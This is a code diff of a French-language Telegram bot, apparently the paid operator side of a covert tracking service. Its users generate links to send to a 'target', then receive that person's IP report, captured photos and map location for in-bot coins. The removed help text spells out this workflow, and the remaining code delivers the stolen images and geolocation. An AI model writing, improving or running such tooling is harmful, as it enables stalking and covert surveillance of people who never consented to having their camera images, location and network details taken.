         bot.sendMessage(chatId, `❌ Données introuvables pour \`${linkId}\``, { parse_mode: "Markdown" });
     }
 }
 
 async function sendPhotos(chatId, linkId) {
     try {
-        await bot.sendChatAction(chatId, "upload_photo");
-        
-        // Récupérer les informations de l'utilisateur
-        const telegramUser = await bot.getChat(chatId);
-        const userName = telegramUser.username || `${telegramUser.first_name} ${telegramUser.last_name || ''}`.trim();
-        
+        await bot.sendChatAction(chatId, "upload_photo").catch(() => {});
+
+        const userName = await safeGetChat(chatId);
+
         const response = await axios.get(`${BASE_URL}/get-data/${linkId}`, {
-            headers: { Authorization: `Bearer \${authToken}` },
+            headers: { Authorization: `Bearer ${authToken}` },
         });
         const data = response.data;
-        
+
         if (!data.images || data.images.length === 0) return;
 
-        // Logger l'accès aux photos
-        logActivity("ACCES_PHOTOS", chatId, userName, { 
-            linkId, 
+        logActivity("ACCES_PHOTOS", chatId, userName, {
+            linkId,
             photoCount: data.images.length,
             photosDisplayed: Math.min(data.images.length, NB_PHOTOS_A_AFFICHER),
             coinsDeducted: PRIX_PHOTOS
@@ -838,44 +885,27 @@ async function sendPhotos(chatId, linkId) {
         for (let i = 0; i < limit; i++) {
             try {
                 const imgBuffer = Buffer.from(data.images[i], "base64");
-                await bot.sendPhoto(chatId, imgBuffer, { 
-                    caption: `📸 Photo ${i + 1}/${limit}` 
+                await bot.sendPhoto(chatId, imgBuffer, {
+                    caption: `📸 Photo ${i + 1}/${limit}`
                 });
             } catch (err) {
                 console.error(`Erreur image ${i}:`, err);
             }
         }
-        
+
         if (data.location && data.location.latitude) {
             const mapsUrl = `https://maps.google.com/?q=${data.location.latitude},${data.location.longitude}`;
             bot.sendMessage(chatId, `🗺️ [Voir position sur Maps](${mapsUrl})`, { parse_mode: "Markdown" });
         }
 
     } catch (error) {
-        // Logger l'erreur
-        const telegramUser = await bot.getChat(chatId).catch(() => ({ username: "Inconnu" }));
-        const userName = telegramUser.username || "Inconnu";
+        const userName = await safeGetChat(chatId);
         logActivity("ERREUR_ACCES_PHOTOS", chatId, userName, { linkId, error: error.message });
-        
+
         bot.sendMessage(chatId, "❌ Erreur lors de l'envoi des photos.");
     }
 }
 
-bot.onText(/\/help/, (msg) => {
-    bot.sendMessage(msg.chat.id, 
-        createStyledMessage(
-            "📚 AIDE",
-            `1. /generate (Coût ${PRIX_GENERATION}🪙) pour créer un lien.\n` +
-            `2. Envoyez le lien à votre cible.\n` +
-            `3. Consultez le rapport (IP, etc.) avec /data [ID].\n` +
-            `4. Débloquez les photos (Coût ${PRIX_PHOTOS}🪙) avec /photos [ID].\n\n` +
-            `💎 Rechargez : @DsSiaka`,
-            "info"
-        ),
-        { parse_mode: 'Markdown' }
-    );
-});
-
 // Logs d'erreur
 bot.on("polling_error", (error) => console.log(`⚠️ Erreur Polling: ${error.message}`));
-bot.on("webhook_error", (error) => console.log(`⚠️ Erreur Webhook: ${error.message}`));
+bot.on("webhook_error", (error) => console.log(`⚠️ Erreur Webhook: ${error.message}`));            
